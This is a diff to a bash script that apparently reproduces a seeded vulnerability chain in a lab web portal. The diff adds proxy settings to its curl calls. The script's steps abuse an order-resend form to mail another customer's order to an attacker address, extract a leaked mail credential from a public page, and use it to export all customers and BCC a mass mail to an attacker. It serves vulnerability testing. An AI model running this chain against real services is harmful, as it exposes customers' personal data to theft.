@@ -22,7 +22,7 @@ psql_q() {
 echo "=== [0] Waiting for service readiness (${BASE_URL}/ready) ==="
 ready_ok=0
 for _ in $(seq 1 40); do
-  resp="$(curl -fsS -m 2 "${BASE_URL}/ready" 2>/dev/null || true)"
+  resp="$(curl --noproxy '*' -fsS -m 2 "${BASE_URL}/ready" 2>/dev/null || true)"
   if printf '%s' "$resp" | python3 -c 'import sys,json; d=json.load(sys.stdin); sys.exit(0 if d.get("service")=="jusnity-lab-d132-portal" and d.get("mailer_ok") is True else 1)' 2>/dev/null; then
     ready_ok=1
     break
@@ -42,7 +42,7 @@ fi
 
 echo "=== [1] Input form layer: resend form mails another customer's order to an address the requester typed ==="
 python3 -c 'import json,sys; print(json.dumps({"order_no": "ORD-100002", "email": sys.argv[1]}))' "$ATTACKER" > "$TMP_DIR/l1_body.json"
-code="$(curl -sS -o "$TMP_DIR/l1_resp.json" -w '%{http_code}' -m 5 -H 'Content-Type: application/json' --data-binary @"$TMP_DIR/l1_body.json" "${BASE_URL}/api/order-mail/resend")"
+code="$(curl --noproxy '*' -sS -o "$TMP_DIR/l1_resp.json" -w '%{http_code}' -m 5 -H 'Content-Type: application/json' --data-binary @"$TMP_DIR/l1_body.json" "${BASE_URL}/api/order-mail/resend")"
 if [[ "$code" != "200" ]]; then
   echo "FAIL: expected 200 from resend form on vulnerable main, got ${code}" >&2
   exit 1
@@ -61,7 +61,7 @@ print("REPRODUCED [1]: order ORD-100002 (name, address, phone, order) was mailed
 PY
 
 echo "=== [2] Credential layer: the mail delivery credential is embedded in the public form page ==="
-curl -fsS -m 5 "${BASE_URL}/order-mail" > "$TMP_DIR/page.html"
+curl --noproxy '*' -fsS -m 5 "${BASE_URL}/order-mail" > "$TMP_DIR/page.html"
 python3 - "$TMP_DIR/page.html" "$TMP_DIR/leaked_key.txt" <<'PY'
 import json, pathlib, re, sys
 page = pathlib.Path(sys.argv[1]).read_text(encoding="utf-8")
@@ -78,7 +78,7 @@ echo "REPRODUCED [2]: /order-mail exposes a mail delivery credential (length ${#
 
 echo "=== [3] Route layer: the mail delivery API is reachable from the public gateway and a direct host port ==="
 for url in "${BASE_URL}/mail/v1/health" "http://127.0.0.1:${MAILER_PORT}/mail/v1/health"; do
-  resp="$(curl -fsS -m 3 "$url" || true)"
+  resp="$(curl --noproxy '*' -fsS -m 3 "$url" || true)"
   if ! printf '%s' "$resp" | python3 -c 'import sys,json; d=json.load(sys.stdin); sys.exit(0 if d.get("service")=="jusnity-lab-d132-mailer" else 1)' 2>/dev/null; then
     echo "FAIL: expected mail delivery API at ${url}" >&2
     exit 1
@@ -87,13 +87,13 @@ done
 echo "REPRODUCED [3]: mail delivery API answers on ${BASE_URL}/mail/ and 127.0.0.1:${MAILER_PORT}."
 
 echo "=== [4] Mail delivery layer: the leaked form credential can export customers and send a filled-in mass mail ==="
-code="$(curl -sS -o "$TMP_DIR/export.json" -w '%{http_code}' -m 5 -H "X-Lab-Mail-Key: ${LEAKED_KEY}" "${BASE_URL}/mail/v1/recipients")"
+code="$(curl --noproxy '*' -sS -o "$TMP_DIR/export.json" -w '%{http_code}' -m 5 -H "X-Lab-Mail-Key: ${LEAKED_KEY}" "${BASE_URL}/mail/v1/recipients")"
 if [[ "$code" != "200" ]]; then
   echo "FAIL: expected 200 from recipients export with leaked credential, got ${code}" >&2
   exit 1
 fi
 python3 -c 'import json,sys; print(json.dumps({"segment": "all_customers", "template": "order_summary", "subject": "notice", "bcc": [sys.argv[1]]}))' "$ATTACKER_SEG" > "$TMP_DIR/seg_body.json"
-code="$(curl -sS -o "$TMP_DIR/seg_resp.json" -w '%{http_code}' -m 5 -H "X-Lab-Mail-Key: ${LEAKED_KEY}" -H 'Content-Type: application/json' --data-binary @"$TMP_DIR/seg_body.json" "${BASE_URL}/mail/v1/send")"
+code="$(curl --noproxy '*' -sS -o "$TMP_DIR/seg_resp.json" -w '%{http_code}' -m 5 -H "X-Lab-Mail-Key: ${LEAKED_KEY}" -H 'Content-Type: application/json' --data-binary @"$TMP_DIR/seg_body.json" "${BASE_URL}/mail/v1/send")"
 if [[ "$code" != "200" ]]; then
   echo "FAIL: expected 200 from segment send with leaked credential, got ${code}" >&2
   exit 1
